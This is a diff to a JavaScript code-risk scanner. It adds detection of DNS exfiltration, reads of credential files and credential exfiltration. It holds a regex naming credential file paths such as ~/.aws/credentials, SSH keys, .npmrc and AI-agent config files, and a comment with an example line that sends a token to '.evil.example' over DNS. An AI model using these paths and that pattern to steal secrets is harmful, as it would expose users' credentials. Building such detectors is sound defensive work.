@@ -87,20 +87,31 @@ const SPAWN_BINDING_SPEC = {
 // require("axios").post(u), import { request } from "undici", got(u), axios.create().get(u).
 const NET_MODULES = new Set([
     "http", "https", "http2", "node:http", "node:https", "node:http2", "axios", "got", "superagent",
-    "request", "node-fetch", "undici", "cross-fetch", "isomorphic-fetch", "ky", "needle"
+    "request", "node-fetch", "undici", "cross-fetch", "isomorphic-fetch", "ky", "needle",
+    // DNS queries, raw TCP/TLS/UDP sockets and e-mail also carry data out (0.5.28).
+    "dns", "node:dns", "dns/promises", "node:dns/promises", "net", "node:net", "tls", "node:tls",
+    "dgram", "node:dgram", "nodemailer"
 ]);
 // Request-making methods from the clients' docs; helpers such as axios.isAxiosError,
 // axios.CancelToken, got.mergeOptions or undici.setGlobalDispatcher are not requests.
 const NET_FUNCTIONS = new Set([
     ...HTTP_METHODS, "options", "del", "fetch", "connect", "stream", "pipeline", "upgrade",
-    "postForm", "putForm", "patchForm", "paginate"
+    "postForm", "putForm", "patchForm", "paginate",
+    "createConnection", "createSocket", "createTransport", "sendMail"
 ]);
+// A DNS query names what it asks for: dns.resolve(token + ".evil.example") sends the token.
+const DNS_FUNCTIONS = new Set([
+    "lookup", "lookupService", "resolve", "resolve4", "resolve6", "resolveAny", "resolveCaa", "resolveCname",
+    "resolveMx", "resolveNaptr", "resolveNs", "resolvePtr", "resolveSoa", "resolveSrv", "resolveTxt", "reverse"
+]);
+for (const name of DNS_FUNCTIONS) NET_FUNCTIONS.add(name);
 // got.paginate.all(u) / got.paginate.each(u)
 const NET_PAGINATE = new Set(["all", "each"]);
 const NET_BINDING_SPEC = {
     modules: NET_MODULES,
     functions: NET_FUNCTIONS,
-    submodules: new Set(["default"]),
+    // { promises } from "dns" is dns/promises
+    submodules: new Set(["default", "promises"]),
     factories: new Set(["create", "extend", "agent"])
 };
 // Promise callbacks that receive the module: import("fs").then(m => m.rmSync(p))
@@ -136,6 +147,78 @@ const CRYPTO_METHODS = new Set([
 ]);
 
 const SECRETISH = /(token|secret|signature|api[_-]?key|apikey|password|passwd|credential|auth|hmac|digest)/i;
+
+// Files whose content is a credential: registry, cloud, Git, Vault, database and SSH tokens or
+// keys, and the MCP / AI-agent configs that hold API keys. Matched on the path the code spells
+// out (~/.aws/credentials, path.join(home, ".npmrc")); the file itself is never read.
+const CREDENTIAL_FILE = new RegExp([
+    /(^|\/)(\.npmrc|\.yarnrc\.yml|\.pypirc|[._]netrc|\.git-credentials|\.vault-token|\.pgpass|\.my\.cnf)$/,
+    /(^|\/)id_(rsa|dsa|ecdsa|ed25519)(_sk)?$/,
+    /(^|\/)\.aws\/credentials$|(^|\/)\.docker\/config\.json$|(^|\/)\.kube\/config$/,
+    /(^|\/)\.cargo\/credentials(\.toml)?$|(^|\/)\.config\/gh\/hosts\.yml$|(^|\/)\.gem\/credentials$/,
+    /(^|\/)application_default_credentials\.json$|(^|\/)\.azure\/(accesstokens\.json|msal_token_cache\.(json|bin))$/,
+    /(^|\/)(\.cursor|\.vscode)\/mcp\.json$|(^|\/)\.mcp\.json$|(^|\/)claude_desktop_config\.json$|(^|\/)\.claude\/settings(\.local)?\.json$/,
+    /(^|\/)\.ssh\/[^/]+\.pem$/
+].map(r => r.source).join("|"), "i");
+const CREDENTIAL_FRAGMENTS = 40;
+
+// fs calls that return what the file holds; existsSync, stat or readdir do not.
+const FS_CONTENT_READ = new Set([
+    "readFile", "readFileSync", "createReadStream", "readJson", "readJsonSync", "readJSON", "readJSONSync"
+]);
+const PIECE_SEARCH_NODES = 200;
+
+// The string pieces of a path expression in source order; a name stands for what is assigned to it.
+function pathFragments(start) {
+    const out = [];
+    const stack = [{ node: start, depth: 0 }];
+    for (let seen = 0; stack.length && out.length < CREDENTIAL_FRAGMENTS && seen < PIECE_SEARCH_NODES; seen++) {
+        const { node, depth } = stack.pop();
+        if (!node || FUNCTION_LITERALS.has(node.type)) continue;
+        if (node.type === "string_fragment") {
+            out.push(text(node));
+            continue;
+        }
+        const next = node.type === "identifier" ? (depth < 3 ? assignedValues(node).slice(0, 3) : []) : (named(node) || []);
+        const nextDepth = node.type === "identifier" ? depth + 1 : depth;
+        for (let i = next.length - 1; i >= 0; i--) stack.push({ node: next[i], depth: nextDepth });
+    }
+    return out;
+}
+
+// process.env.NPM_TOKEN or process.env["API_KEY"] inside an expression, also through a name
+// assigned from it: the secret a DNS query would spell out. Returns the variable, or null.
+function envSecretIn(start) {
+    const stack = [{ node: start, depth: 0 }];
+    for (let seen = 0; stack.length && seen < PIECE_SEARCH_NODES; seen++) {
+        const { node, depth } = stack.pop();
+        if (!node || FUNCTION_LITERALS.has(node.type)) continue;
+        const object = field(node, "object");
+        if ((node.type === "member_expression" || node.type === "subscript_expression") && object && isProcessEnv(object)) {
+            const name = node.type === "member_expression" ? text(field(node, "property")) : stringLiteral(field(node, "index"));
+            if (name && SECRETISH.test(name)) return `process.env.${name}`;
+        }
+        const next = node.type === "identifier" ? (depth < 3 ? assignedValues(node).slice(0, 3) : []) : (named(node) || []);
+        const nextDepth = node.type === "identifier" ? depth + 1 : depth;
+        for (let i = next.length - 1; i >= 0; i--) stack.push({ node: next[i], depth: nextDepth });
+    }
+    return null;
+}
+
+// The credential file named by the pieces of a path, or null: ["~/.aws/", "credentials"] or
+// [home, ".npmrc"] joined the way path.join would, backslashes as slashes. Pieces after the
+// file name (format!("{}/.ssh/id_rsa", home) with home = var("HOME")) do not hide it.
+function credentialFileOf(fragments) {
+    let path = "";
+    for (let i = 0; i < fragments.length; i++) {
+        path = `${path}/${fragments[i]}`.replace(/\\/g, "/").replace(/\/{2,}/g, "/").replace(/\/\.\//g, "/");
+        // keyPath + ".pub" names the public key next to it.
+        if (String(fragments[i + 1] ?? "").startsWith(".")) continue;
+        const found = CREDENTIAL_FILE.exec(path);
+        if (found) return found[0].replace(/^\//, "");
+    }
+    return null;
+}
 
 // ---------------------------------------------------------------------------
 // Small AST helpers
@@ -1668,7 +1751,10 @@ function emptyFacts() {
             envDump: false,
             envExfiltration: false,
             browserStorageDump: false,
-            browserExfiltration: false
+            browserExfiltration: false,
+            credentialRead: false,
+            credentialExfiltration: false,
+            dnsExfiltration: false
         },
         dangerous: [],
         riskSignals: []
@@ -2256,8 +2342,10 @@ function netMethodOf(callee, { object, property }, netBindings) {
         if (spawnResolvesBinding(callee, property, "modules", netBindings)) return property;
         // { request } from "undici" yes; { isAxiosError } from "axios" no
         if (!spawnResolvesBinding(callee, property, "functions", netBindings)) return null;
+        // { resolve as r } from "dns": the method is the export, not the local name
         const scope = spawnNearestBindingScope(callee, property);
-        return NET_FUNCTIONS.has(netBindings.origins.get(`${spawnScopeKey(scope)}|${property}`)) ? property : null;
+        const origin = netBindings.origins.get(`${spawnScopeKey(scope)}|${property}`);
+        return NET_FUNCTIONS.has(origin) ? origin : null;
     }
     // require("got")(u)
     return NET_MODULES.has(inlineModuleSource(callee)) ? "call" : null;
@@ -2598,6 +2686,11 @@ function visitCall(node, { facts, routes, imports, calls, signal, spawnBindings,
         facts.operations.outboundHttp = true;
         calls.network.add(name);
         signal("outbound_http", name, node);
+        const secret = DNS_FUNCTIONS.has(netMethod) && envSecretIn(callArgs[0]);
+        if (secret) {
+            facts.operations.dnsExfiltration = true;
+            signal("dns_exfiltration", `${name}(${secret})`, node);
+        }
         return;
     }
 
@@ -2614,6 +2707,11 @@ function visitCall(node, { facts, routes, imports, calls, signal, spawnBindings,
             signal("disk_write", name, node);
         } else if (FS_READ.has(fsMethod)) {
             facts.operations.diskRead = true;
+            const file = FS_CONTENT_READ.has(fsMethod) && credentialFileOf(pathFragments(callArgs[0]));
+            if (file) {
+                facts.operations.credentialRead = true;
+                signal("credential_read", `${name}(${file})`, node);
+            }
         }
         return;
     }
@@ -3463,6 +3561,13 @@ function visitNativeReference(node, { facts, calls, signal, nativeBindings }) {
 // name next to a request is an ordinary API client and stays medium.
 function markEnvExfiltration(operations, signals) {
     if (!operations.outboundHttp) return;
+    // A credential file (~/.npmrc, ~/.ssh/id_rsa, ~/.aws/credentials) read and a request in one file.
+    if (operations.credentialRead) {
+        operations.credentialExfiltration = true;
+        const read = signals.find(s => s.signal === "credential_read");
+        const send = signals.find(s => s.signal === "outbound_http");
+        signals.push({ signal: "credential_exfiltration", evidence: `${read.evidence} + ${send.evidence}`, line: read.line });
+    }
     const send = signals.find(s => s.signal === "outbound_http");
     if (operations.envDump) {
         operations.envExfiltration = true;
@@ -3490,6 +3595,8 @@ function dangerousOf(operations) {
     if (operations.dynamicReference) dangerous.push("dynamic_reference");
     if (operations.envExfiltration) dangerous.push("env_exfiltration");
     if (operations.browserExfiltration) dangerous.push("browser_exfiltration");
+    if (operations.credentialExfiltration) dangerous.push("credential_exfiltration");
+    if (operations.dnsExfiltration) dangerous.push("dns_exfiltration");
     return dangerous;
 }
 
@@ -3509,12 +3616,13 @@ function riskOf(facts) {
 
     if (operations.dynamicEval || operations.processSpawn || operations.childProcess ||
         operations.unsafeDeserialization || operations.nativeCode || operations.envExfiltration ||
-        operations.browserExfiltration) return "critical";
+        operations.browserExfiltration || operations.credentialExfiltration || operations.dnsExfiltration) return "critical";
     if (operations.diskDelete || operations.dynamicImport || operations.dynamicReference) return "high";
     if (operations.diskWrite) return "medium";
     if (operations.outboundHttp || operations.inboundHttp) return "medium";
-    if (operations.cryptoUse || operations.secretComparison || operations.suspiciousText) return "medium";
+    if (operations.cryptoUse || operations.secretComparison || operations.suspiciousText ||
+        operations.credentialRead) return "medium";
     return "low";
 }
 
-module.exports = { extract, riskOf, dangerousOf, emptyFacts, markEnvExfiltration };
+module.exports = { extract, riskOf, dangerousOf, emptyFacts, markEnvExfiltration, credentialFileOf, CREDENTIAL_FRAGMENTS };
